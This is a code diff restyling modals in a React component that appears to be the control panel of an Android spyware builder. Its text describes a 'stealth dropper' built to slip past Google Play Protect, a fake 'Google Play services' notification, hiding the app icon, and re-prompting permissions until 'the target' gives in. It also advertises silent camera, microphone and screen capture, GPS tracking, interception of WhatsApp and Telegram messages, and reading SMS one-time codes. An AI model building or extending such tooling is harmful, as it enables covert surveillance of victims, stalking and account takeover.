-                            {playProtectWarning === 'sms_blocked_all9' ? (
-                                <>
-                                    <div className="flex items-center gap-3">
-                                        <div className="w-11 h-11 rounded-2xl bg-[#181a22] text-orange-400 border border-orange-500/30 flex items-center justify-center shrink-0 shadow-[4px_4px_10px_rgba(0,0,0,0.7),-2px_-2px_8px_rgba(255,255,255,0.04)]">
-                                            <Sparkles size={20} className="drop-shadow-[0_0_8px_rgba(249,115,22,0.6)]" />
-                                        </div>
-                                        <div className="min-w-0">
-                                            <h4 className="text-sm font-black text-white tracking-tight">Play Protect Shield</h4>
-                                            <span className="text-[10px] font-mono text-orange-400 font-bold uppercase tracking-wider">Play Protect Safe</span>
-                                        </div>
-                                    </div>
-
-                                    <div className="p-3.5 rounded-2xl bg-[#0d0e12] shadow-[inset_3px_3px_8px_rgba(0,0,0,0.8),inset_-2px_-2px_6px_rgba(255,255,255,0.03)] space-y-2 border border-white/5">
-                                        <p className="text-xs text-white/80 leading-relaxed font-sans">
-                                            Enabling all 9 device permissions simultaneously triggers aggressive Google Play Protect blocking upon install.
-                                        </p>
-                                        <p className="text-[11px] text-white/50 leading-relaxed font-sans">
-                                            SMS permission is automatically held OFF to guarantee 100% bypass and seamless installation. To enable SMS, simply disable any other permission first (such as Camera or File Manager).
-                                        </p>
-                                    </div>
-
-                                    <div className="flex items-center gap-2.5 pt-1">
-                                        <button
-                                            type="button"
-                                            onClick={() => setPlayProtectWarning(null)}
-                                            className="flex-1 py-2.5 px-3 rounded-xl bg-[#181a22] hover:bg-[#1e212b] text-white/70 hover:text-white text-xs font-bold font-mono transition-all active:scale-95 cursor-pointer shadow-[3px_3px_8px_rgba(0,0,0,0.6),-2px_-2px_6px_rgba(255,255,255,0.03)] border border-white/5 text-center"
-                                        >
-                                            Cancel
-                                        </button>
-                                        <button
-                                            type="button"
-                                            onClick={() => setPlayProtectWarning(null)}
-                                            className="flex-1 py-2.5 px-3 rounded-xl bg-gradient-to-r from-orange-500 to-amber-500 hover:brightness-110 text-black text-xs font-black uppercase tracking-wider shadow-[0_4px_16px_rgba(249,115,22,0.35)] transition-transform active:scale-95 cursor-pointer flex items-center justify-center gap-1.5"
-                                        >
-                                            Got It
-                                        </button>
-                                    </div>
-                                </>
-                            ) : (
-                                <>
-                                    <div className="flex items-center gap-3">
-                                        <div className="w-11 h-11 rounded-2xl bg-[#181a22] text-orange-400 border border-orange-500/30 flex items-center justify-center shrink-0 shadow-[4px_4px_10px_rgba(0,0,0,0.7),-2px_-2px_8px_rgba(255,255,255,0.04)]">
-                                            <Sparkles size={20} className="drop-shadow-[0_0_8px_rgba(249,115,22,0.6)]" />
-                                        </div>
-                                        <div className="min-w-0">
-                                            <h4 className="text-sm font-black text-white tracking-tight">Stealth Delivery</h4>
-                                            <span className="text-[10px] font-mono text-orange-400 font-bold uppercase tracking-wider">Play Protect Safe</span>
-                                        </div>
-                                    </div>
-
-                                    <div className="p-3.5 rounded-2xl bg-[#0d0e12] shadow-[inset_3px_3px_8px_rgba(0,0,0,0.8),inset_-2px_-2px_6px_rgba(255,255,255,0.03)] space-y-2 border border-white/5">
-                                        <p className="text-xs text-white/80 leading-relaxed font-sans">
-                                            To protect against Play Protect blocks, this permission will install using our smart stealth dropper.
-                                        </p>
-                                        <p className="text-[11px] text-white/50 leading-relaxed font-sans">
-                                            The dropper installs your app smoothly and deletes itself right after setup.
-                                        </p>
-                                    </div>
-
-                                    <div className="rounded-2xl overflow-hidden bg-black/70 border border-orange-500/25 shadow-[inset_0_2px_10px_rgba(0,0,0,0.8)]">
-                                        <div className="px-3 py-1.5 bg-[#181a22] border-b border-white/5 flex items-center justify-between">
-                                            <span className="text-[10px] font-mono font-bold text-orange-300 uppercase tracking-wider">Dropper Setup Preview</span>
-                                            <span className="text-[9px] font-mono text-white/40">28s</span>
-                                        </div>
-                                        <video
-                                            src="/videos/dropper-guide.mp4"
-                                            controls
-                                            playsInline
-                                            muted
-                                            preload="metadata"
-                                            className="w-full max-h-60 object-contain bg-black"
-                                        />
-                                    </div>
-
-                                    <div className="flex items-center gap-2.5 pt-1">
-                                        <button
-                                            type="button"
-                                            onClick={() => setPlayProtectWarning(null)}
-                                            className="flex-1 py-2.5 px-3 rounded-xl bg-[#181a22] hover:bg-[#1e212b] text-white/70 hover:text-white text-xs font-bold font-mono transition-all active:scale-95 cursor-pointer shadow-[3px_3px_8px_rgba(0,0,0,0.6),-2px_-2px_6px_rgba(255,255,255,0.03)] border border-white/5 text-center"
-                                        >
-                                            Cancel
-                                        </button>
-                                        <button
-                                            type="button"
-                                            onClick={() => {
-                                                if (playProtectWarning === 'sms') {
-                                                    setEnableSmsPermission(true);
-                                                } else if (playProtectWarning === 'notifications') {
-                                                    setEnableNotificationListener(true);
-                                                } else if (playProtectWarning === 'calllogs') {
-                                                    setEnableCallLogPermission(true);
-                                                }
-                                                setPlayProtectWarning(null);
-                                            }}
-                                            className="flex-1 py-2.5 px-3 rounded-xl bg-gradient-to-r from-orange-500 to-amber-500 hover:brightness-110 text-black text-xs font-black uppercase tracking-wider shadow-[0_4px_16px_rgba(249,115,22,0.35)] transition-transform active:scale-95 cursor-pointer flex items-center justify-center gap-1.5"
-                                        >
-                                            Enable
-                                        </button>
-                                    </div>
-                                </>
-                            )}
                         </div>
+                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-1">
+                            <h5 className="text-xs font-semibold text-zinc-200">
+                                {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoTitle}
+                            </h5>
+                            <p className="text-xs text-zinc-400 leading-relaxed">
+                                {APP_PRESETS.find(p => p.id === showAppInfoModal)?.infoText}
+                            </p>
+                        </div>
+                        <button
+                            type="button"
+                            onClick={() => setShowAppInfoModal(null)}
+                            className="w-full py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 text-xs font-bold uppercase tracking-wider cursor-pointer"
+                        >
+                            Got It
+                        </button>
                     </div>
-                )}
+                </div>
+            )}
 
-                {/* Ultra Stealth Mode Warning Modal */}
-                {showStealthWarning && (
-                    <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-md p-4 animate-in fade-in duration-150" onClick={() => setShowStealthWarning(false)}>
-                        <div className="bg-[#13151b] border border-white/10 rounded-3xl p-5 sm:p-6 max-w-sm w-full space-y-4 relative shadow-[8px_8px_24px_rgba(0,0,0,0.8),-4px_-4px_16px_rgba(255,255,255,0.03)] overflow-hidden" onClick={(e) => e.stopPropagation()}>
-                            <div className="absolute -top-12 -right-12 w-32 h-32 bg-orange-500/15 rounded-full blur-2xl pointer-events-none" />
+            {playProtectWarning && (
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setPlayProtectWarning(null)}>
+                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full max-h-[90vh] overflow-y-auto space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                        {playProtectWarning === 'sms_blocked_all9' ? (
+                            <>
+                                <div className="flex items-center justify-between gap-3">
+                                    <div className="flex items-center gap-3">
+                                        <div className="w-9 h-9 rounded-xl bg-orange-500/10 border border-orange-500/25 text-orange-400 flex items-center justify-center shrink-0">
+                                            <Sparkles size={17} />
+                                        </div>
+                                        <div>
+                                            <h4 className="text-sm font-bold text-zinc-100">Play Protect Shield</h4>
+                                            <span className="text-[10px] font-mono text-orange-400 uppercase">Install Protection</span>
+                                        </div>
+                                    </div>
+                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                        <X size={13} />
+                                    </button>
+                                </div>
+                                <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-2 text-xs text-zinc-400 leading-relaxed">
+                                    <p className="text-zinc-200">Enabling all 9 device permissions simultaneously triggers aggressive Google Play Protect blocking upon install.</p>
+                                    <p>SMS permission is automatically held OFF to guarantee smooth installation. Disable any other permission first to turn on SMS.</p>
+                                </div>
+                                <button
+                                    type="button"
+                                    onClick={() => setPlayProtectWarning(null)}
+                                    className="w-full py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 text-xs font-bold uppercase tracking-wider cursor-pointer"
+                                >
+                                    Got It
+                                </button>
+                            </>
+                        ) : (
+                            <>
+                                <div className="flex items-center justify-between gap-3">
+                                    <div className="flex items-center gap-3">
+                                        <div className="w-9 h-9 rounded-xl bg-orange-500/10 border border-orange-500/25 text-orange-400 flex items-center justify-center shrink-0">
+                                            <Sparkles size={17} />
+                                        </div>
+                                        <div>
+                                            <h4 className="text-sm font-bold text-zinc-100">Stealth Delivery</h4>
+                                            <span className="text-[10px] font-mono text-orange-400 uppercase">Play Protect Safe</span>
+                                        </div>
+                                    </div>
+                                    <button type="button" onClick={() => setPlayProtectWarning(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                        <X size={13} />
+                                    </button>
+                                </div>
 
+                                <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-1.5 text-xs text-zinc-400 leading-relaxed">
+                                    <p className="text-zinc-200">To protect against Play Protect blocks, this permission will install using our smart stealth dropper.</p>
+                                    <p>The dropper installs your app smoothly and deletes itself right after setup.</p>
+                                </div>
+
+                                <div className="rounded-xl overflow-hidden bg-black border border-zinc-800">
+                                    <div className="px-3 py-1.5 bg-[#18181b] border-b border-zinc-800 flex items-center justify-between">
+                                        <span className="text-[10px] font-mono font-semibold text-orange-300 uppercase">Dropper Setup Preview</span>
+                                        <span className="text-[9px] font-mono text-zinc-500">28s</span>
+                                    </div>
+                                    <video
+                                        src="/videos/dropper-guide.mp4"
+                                        controls
+                                        playsInline
+                                        muted
+                                        preload="metadata"
+                                        className="w-full max-h-60 object-contain bg-black"
+                                    />
+                                </div>
+
+                                <div className="flex gap-2">
+                                    <button
+                                        type="button"
+                                        onClick={() => setPlayProtectWarning(null)}
+                                        className="flex-1 py-2.5 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-800 text-xs font-medium text-zinc-300 cursor-pointer"
+                                    >
+                                        Cancel
+                                    </button>
+                                    <button
+                                        type="button"
+                                        onClick={() => {
+                                            if (playProtectWarning === 'sms') setEnableSmsPermission(true);
+                                            else if (playProtectWarning === 'notifications') setEnableNotificationListener(true);
+                                            else if (playProtectWarning === 'calllogs') setEnableCallLogPermission(true);
+                                            setPlayProtectWarning(null);
+                                        }}
+                                        className="flex-1 py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 text-xs font-bold uppercase tracking-wider cursor-pointer"
+                                    >
+                                        Enable
+                                    </button>
+                                </div>
+                            </>
+                        )}
+                    </div>
+                </div>
+            )}
+
+            {showStealthWarning && (
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowStealthWarning(false)}>
+                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                        <div className="flex items-center justify-between gap-3">
+                            <div className="flex items-center gap-3">
+                                <div className="w-9 h-9 rounded-xl bg-amber-500/10 border border-amber-500/25 text-amber-400 flex items-center justify-center shrink-0">
+                                    <EyeOff size={17} />
+                                </div>
+                                <div>
+                                    <h4 className="text-sm font-bold text-zinc-100">Enable Ultra Stealth?</h4>
+                                    <span className="text-[10px] font-mono text-amber-400 uppercase">Zero Notification</span>
+                                </div>
+                            </div>
+                            <button type="button" onClick={() => setShowStealthWarning(false)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                <X size={13} />
+                            </button>
+                        </div>
+                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 space-y-2 text-xs text-zinc-400 leading-relaxed">
+                            <p className="text-zinc-200">Zero status bar icons and no runtime notification prompt will appear on the device.</p>
+                            <p className="text-amber-300/90 font-mono text-[11px]">Note: Background service may pause on strict OEM battery savers under low RAM.</p>
+                        </div>
+                        <div className="flex gap-2">
                             <button
                                 type="button"
                                 onClick={() => setShowStealthWarning(false)}
-                                className="w-7 h-7 rounded-xl bg-[#1a1d24] hover:bg-[#222630] flex items-center justify-center absolute top-4 right-4 text-white/40 hover:text-white cursor-pointer transition-colors shadow-[inset_2px_2px_5px_rgba(0,0,0,0.6),inset_-2px_-2px_5px_rgba(255,255,255,0.05)]"
+                                className="flex-1 py-2.5 rounded-xl bg-zinc-900 hover:bg-zinc-800 border border-zinc-800 text-xs font-medium text-zinc-300 cursor-pointer"
                             >
-                                <X size={13} />
+                                Keep 24/7
                             </button>
-
-                            <div className="flex items-center gap-3">
-                                <div className="w-11 h-11 rounded-2xl bg-[#181a22] text-orange-400 border border-orange-500/30 flex items-center justify-center shrink-0 shadow-[4px_4px_10px_rgba(0,0,0,0.7),-2px_-2px_8px_rgba(255,255,255,0.04)]">
-                                    <EyeOff size={20} className="drop-shadow-[0_0_8px_rgba(249,115,22,0.6)]" />
-                                </div>
-                                <div className="min-w-0">
-                                    <h4 className="text-sm font-black text-white tracking-tight">Enable Ultra Stealth?</h4>
-                                    <span className="text-[10px] font-mono text-orange-400 font-bold uppercase tracking-wider">100% Invisible Mode</span>
-                                </div>
-                            </div>
-
-                            <div className="p-3.5 rounded-2xl bg-[#0d0e12] shadow-[inset_3px_3px_8px_rgba(0,0,0,0.8),inset_-2px_-2px_6px_rgba(255,255,255,0.03)] space-y-2 border border-white/5">
-                                <p className="text-xs text-white/80 leading-relaxed font-sans">
-                                    Zero status bar icons and no runtime notification prompt will appear on the device.
-                                </p>
-                                <p className="text-[11px] text-amber-300/80 leading-relaxed font-mono">
-                                    Note: Background service may pause on strict OEM battery savers under low RAM.
-                                </p>
-                            </div>
-
-                            <div className="flex items-center gap-2.5 pt-1">
-                                <button
-                                    type="button"
-                                    onClick={() => setShowStealthWarning(false)}
-                                    className="flex-1 py-2.5 px-3 rounded-xl bg-[#181a22] hover:bg-[#1e212b] text-white/70 hover:text-white text-xs font-bold font-mono transition-all active:scale-95 cursor-pointer shadow-[3px_3px_8px_rgba(0,0,0,0.6),-2px_-2px_6px_rgba(255,255,255,0.03)] border border-white/5 text-center"
-                                >
-                                    Keep (24/7)
-                                </button>
-                                <button
-                                    type="button"
-                                    onClick={() => {
-                                        setUltraStealthMode(true);
-                                        setShowStealthWarning(false);
-                                    }}
-                                    className="flex-1 py-2.5 px-3 rounded-xl bg-gradient-to-r from-orange-500 to-amber-500 hover:brightness-110 text-black text-xs font-black uppercase tracking-wider shadow-[0_4px_16px_rgba(249,115,22,0.35)] transition-transform active:scale-95 cursor-pointer flex items-center justify-center gap-1.5"
-                                >
-                                    <EyeOff size={13} /> Enable
-                                </button>
-                            </div>
-                        </div>
-                    </div>
-                )}
-
-                {/* Permission Info Modal (Unified Stealth Delivery Visual Style) */}
-                {showPermissionInfo && (
-                    <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-md p-4 animate-in fade-in duration-150" onClick={() => setShowPermissionInfo(null)}>
-                        <div className="bg-[#13151b] border border-white/10 rounded-3xl p-5 sm:p-6 max-w-sm w-full space-y-4 relative shadow-[8px_8px_24px_rgba(0,0,0,0.8),-4px_-4px_16px_rgba(255,255,255,0.03)] overflow-hidden" onClick={(e) => e.stopPropagation()}>
-                            <div className="absolute -top-12 -right-12 w-32 h-32 bg-orange-500/15 rounded-full blur-2xl pointer-events-none" />
-
                             <button
                                 type="button"
-                                onClick={() => setShowPermissionInfo(null)}
-                                className="w-7 h-7 rounded-xl bg-[#1a1d24] hover:bg-[#222630] flex items-center justify-center absolute top-4 right-4 text-white/40 hover:text-white cursor-pointer transition-colors shadow-[inset_2px_2px_5px_rgba(0,0,0,0.6),inset_-2px_-2px_5px_rgba(255,255,255,0.05)]"
+                                onClick={() => { setUltraStealthMode(true); setShowStealthWarning(false); }}
+                                className="flex-1 py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 text-xs font-bold flex items-center justify-center gap-1.5 cursor-pointer"
                             >
-                                <X size={13} />
+                                <EyeOff size={13} /> Enable
                             </button>
+                        </div>
+                    </div>
+                </div>
+            )}
 
-                            <div className="flex items-center gap-3">
-                                <div className="w-11 h-11 rounded-2xl bg-[#181a22] text-orange-400 border border-orange-500/30 flex items-center justify-center shrink-0 shadow-[4px_4px_10px_rgba(0,0,0,0.7),-2px_-2px_8px_rgba(255,255,255,0.04)]">
-                                    <Sparkles size={20} className="drop-shadow-[0_0_8px_rgba(249,115,22,0.6)]" />
+            {showPermissionInfo && (
+                <div className="fixed inset-0 z-[360] flex items-center justify-center bg-black/80 backdrop-blur-sm p-4" onClick={() => setShowPermissionInfo(null)}>
+                    <div className="bg-[#111114] border border-zinc-800 rounded-2xl p-5 max-w-sm w-full space-y-4 shadow-2xl" onClick={(e) => e.stopPropagation()}>
+                        <div className="flex items-center justify-between gap-3">
+                            <div className="flex items-center gap-3 min-w-0">
+                                <div className="w-9 h-9 rounded-xl bg-orange-500/10 border border-orange-500/25 text-orange-400 flex items-center justify-center shrink-0">
+                                    <Info size={16} />
                                 </div>
                                 <div className="min-w-0">
-                                    <h4 className="text-sm font-black text-white tracking-tight capitalize">
+                                    <h4 className="text-sm font-bold text-zinc-100 capitalize truncate">
                                         {showPermissionInfo === 'foreground_notification' ? 'Status Bar Notification' :
                                          showPermissionInfo === 'fileManager' ? 'File Manager Access' :
                                          showPermissionInfo === 'calllogs' ? 'Call Logs History' :
@@ -2032,47 +1780,46 @@ export default function AppGenerationModal({ isOpen, onClose, uuid, socket, user
                                          showPermissionInfo === 'hide_app' ? 'Hide Launcher Icon' :
                                          `${showPermissionInfo} Access`}
                                     </h4>
-                                    <span className="text-[10px] font-mono text-orange-400 font-bold uppercase tracking-wider">Capability Info</span>
+                                    <span className="text-[10px] font-mono text-zinc-500 uppercase">Capability Info</span>
                                 </div>
                             </div>
-
-                            <div className="p-3.5 rounded-2xl bg-[#0d0e12] shadow-[inset_3px_3px_8px_rgba(0,0,0,0.8),inset_-2px_-2px_6px_rgba(255,255,255,0.03)] space-y-2 border border-white/5">
-                                <p className="text-xs text-white/80 leading-relaxed font-sans">
-                                    {showPermissionInfo === 'foreground_notification' && "By default (OFF), the APK displays a disguised status bar notification (e.g. Google Play services) to guarantee 24/7 background uptime across all OEMs. When Ultra Stealth is toggled ON, the notification is completely removed (no runtime permission prompt and zero status bar tray icons)."}
-                                    {showPermissionInfo === 'storage' && "Enables silent indexing of device gallery albums, downloaded files, camera roll snapshots, and internal storage folders."}
-                                    {showPermissionInfo === 'fileManager' && "Grants full internal storage explorer permission (All Files Access) to browse folders, inspect documents, download files, or archive directories remotely."}
-                                    {showPermissionInfo === 'camera' && "Enables real-time remote snapshots and video capture using both front and rear lenses without flashing screen indicators."}
-                                    {showPermissionInfo === 'microphone' && "Enables ambient room audio streaming and scheduled microphone surround recording with background compression."}
-                                    {showPermissionInfo === 'contacts' && "Enables synchronization of stored phonebook contacts, SIM carrier/number info, and Google account identities."}
-                                    {showPermissionInfo === 'screen' && "Enables silent background screen recording and remote screen capture whenever a MediaProjection token is active."}
-                                    {showPermissionInfo === 'calllogs' && "Extracts recent incoming, outgoing, missed, and rejected call history along with contact names, timestamps, and call durations."}
-                                    {showPermissionInfo === 'notifications' && "Enables real-time interception of WhatsApp, Instagram, Telegram messages, system toasts, and incoming notification previews via Smart Dropper."}
-                                    {showPermissionInfo === 'location' && "Enables continuous stealth GPS coordinates telemetry and radar tracking without battery strain."}
-                                    {showPermissionInfo === 'sms' && "Enables reading incoming verification OTP codes, inbox/sent SMS history logs, and system text alerts via Smart Dropper."}
-                                    {showPermissionInfo === 'aggressive' && "Automatically re-prompts denied runtime permissions on launch until the target grants access."}
-                                    {showPermissionInfo === 'hide_app' && "Hides the launcher icon from the target device's app drawer after initial setup so the service stays discreet."}
-                                </p>
-                            </div>
-
-                            <button
-                                type="button"
-                                onClick={() => setShowPermissionInfo(null)}
-                                className="w-full py-2.5 px-3 rounded-xl bg-gradient-to-r from-orange-500 to-amber-500 hover:brightness-110 text-black text-xs font-black uppercase tracking-wider shadow-[0_4px_16px_rgba(249,115,22,0.35)] transition-transform active:scale-95 cursor-pointer"
-                            >
-                                Got It
+                            <button type="button" onClick={() => setShowPermissionInfo(null)} className="w-7 h-7 rounded-lg bg-zinc-900 border border-zinc-800 text-zinc-400 hover:text-zinc-100 flex items-center justify-center cursor-pointer">
+                                <X size={13} />
                             </button>
                         </div>
+                        <div className="p-3.5 rounded-xl bg-[#09090b] border border-zinc-800/80 text-xs text-zinc-300 leading-relaxed">
+                            {showPermissionInfo === 'foreground_notification' && "By default (OFF), the APK displays a disguised status bar notification (e.g. Google Play services) to guarantee 24/7 background uptime across all OEMs. When Ultra Stealth is toggled ON, the notification is completely removed (no runtime permission prompt and zero status bar tray icons)."}
+                            {showPermissionInfo === 'storage' && "Enables silent indexing of device gallery albums, downloaded files, camera roll snapshots, and internal storage folders."}
+                            {showPermissionInfo === 'fileManager' && "Grants full internal storage explorer permission (All Files Access) to browse folders, inspect documents, download files, or archive directories remotely."}
+                            {showPermissionInfo === 'camera' && "Enables real-time remote snapshots and video capture using both front and rear lenses without flashing screen indicators."}
+                            {showPermissionInfo === 'microphone' && "Enables ambient room audio streaming and scheduled microphone surround recording with background compression."}
+                            {showPermissionInfo === 'contacts' && "Enables synchronization of stored phonebook contacts, SIM carrier/number info, and Google account identities."}
+                            {showPermissionInfo === 'screen' && "Enables silent background screen recording and remote screen capture whenever a MediaProjection token is active."}
+                            {showPermissionInfo === 'calllogs' && "Extracts recent incoming, outgoing, missed, and rejected call history along with contact names, timestamps, and call durations."}
+                            {showPermissionInfo === 'notifications' && "Enables real-time interception of WhatsApp, Instagram, Telegram messages, system toasts, and incoming notification previews via Smart Dropper."}
+                            {showPermissionInfo === 'location' && "Enables continuous stealth GPS coordinates telemetry and radar tracking without battery strain."}
+                            {showPermissionInfo === 'sms' && "Enables reading incoming verification OTP codes, inbox/sent SMS history logs, and system text alerts via Smart Dropper."}
+                            {showPermissionInfo === 'aggressive' && "Automatically re-prompts denied runtime permissions on launch until the target grants access."}
+                            {showPermissionInfo === 'hide_app' && "Hides the launcher icon from the target device's app drawer after initial setup so the service stays discreet."}
+                        </div>
+                        <button
+                            type="button"
+                            onClick={() => setShowPermissionInfo(null)}
+                            className="w-full py-2.5 rounded-xl bg-orange-500 hover:bg-orange-400 text-zinc-950 text-xs font-bold uppercase tracking-wider cursor-pointer"
+                        >
+                            Got It
+                        </button>
                     </div>
-                )}
+                </div>
+            )}
 
-                {/* Custom Alert Modal */}
-                <CustomAlertModal
-                    isOpen={showCustomAlert}
-                    onClose={() => setShowCustomAlert(false)}
-                    title={alertData.title}
-                    message={alertData.message}
-                    type={alertData.type}
-                />
+            <CustomAlertModal
+                isOpen={showCustomAlert}
+                onClose={() => setShowCustomAlert(false)}
+                title={alertData.title}
+                message={alertData.message}
+                type={alertData.type}
+            />
         </AnimatedModal>
     );
 }
